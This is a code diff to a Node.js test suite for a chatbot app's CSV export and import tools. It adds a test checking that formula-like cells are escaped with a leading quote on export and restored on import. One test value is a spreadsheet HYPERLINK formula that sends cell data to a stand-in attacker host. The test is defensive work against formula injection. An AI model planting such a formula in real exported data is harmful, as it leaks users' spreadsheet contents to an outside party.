@@ -1,5 +1,5 @@
 import assert from "node:assert/strict";
-import { mkdir, mkdtemp, readFile, rm, writeFile } from "node:fs/promises";
+import { mkdir, mkdtemp, readFile, rm, stat, writeFile } from "node:fs/promises";
 import os from "node:os";
 import path from "node:path";
 import test from "node:test";
@@ -45,7 +45,8 @@ test("bots export, import and change many records through CSV files", async (con
   const turn = (person) => buildAppTools({
     apps, directory: records.directory, call: person, botId, chatBotId: chat.chatBotIds.get(botId), userId, isBuilder: false,
     after: [], attempted, via: null, postLead: async () => {}, attempt: async () => ({}),
-    fileAt: async (wanted) => ({ real: real(wanted), folder: "chat" }),
+    // As the file store answers one (files.store.existingFile): its real path, its folder and its stat.
+    fileAt: async (wanted) => ({ real: real(wanted), folder: "chat", stat: await stat(real(wanted)) }),
     writeFile: async (wanted, text) => {
       await mkdir(path.dirname(real(wanted)), { recursive: true });
       await writeFile(real(wanted), text);
@@ -157,6 +158,24 @@ test("bots export, import and change many records through CSV files", async (con
     const over = await importing("name\nE3\nE4\n");
     assert.deepEqual([over.status, over.json.error], [429, "This command may write 1 more rows, and the file has 2: run another command for the rest."]);
     assert.equal((await importing("name\nE3\n")).json.imported, 1);
+  });
+
+  await test("an export writes text a spreadsheet would run as a formula after a quote, and an import reads it back without", async () => {
+    await registry.createTable(owner, { key: "remarks", fields: [{ key: "text", type: "text", required: true }] }, call);
+    // (A record's text never starts with a tab or a carriage return: the gate trims them.)
+    const risky = ["=HYPERLINK(\"https://evil.example/?\"&A1,\"Open\")", "+1+2", "-3", "@SUM(A1)", "plain", "'quoted"];
+    for (const text of risky) await apps.gate.create(home.ctx(owner), "remarks", { text });
+    const exported = await run(tools.dataExport, { table: "remarks", path: "/files/chat/remarks.csv" });
+    assert.equal(exported.rows, risky.length);
+    const cells = (await sheet("/files/chat/remarks.csv")).slice(1).map(([, text]) => text);
+    assert.deepEqual(cells.sort(), [
+      "'+1+2", "'-3", "'=HYPERLINK(\"https://evil.example/?\"&A1,\"Open\")", "'@SUM(A1)", "'quoted", "plain"
+    ].sort());
+    // The same file imported again holds the very same texts.
+    const imported = await run(tools.dataImport, { table: "remarks", path: "/files/chat/remarks.csv" });
+    assert.equal(imported.imported, risky.length, JSON.stringify(imported));
+    const texts = (await apps.gate.read(home.ctx(owner), "remarks", { page: { size: 50 } })).records.map((record) => Object.values(record).find((value) => typeof value === "string" && risky.includes(value)));
+    assert.deepEqual(texts.sort(), [...risky, ...risky].sort());
   });
 
   await test("many rows go in pages, and an export's statements follow its pages, not its rows", async () => {
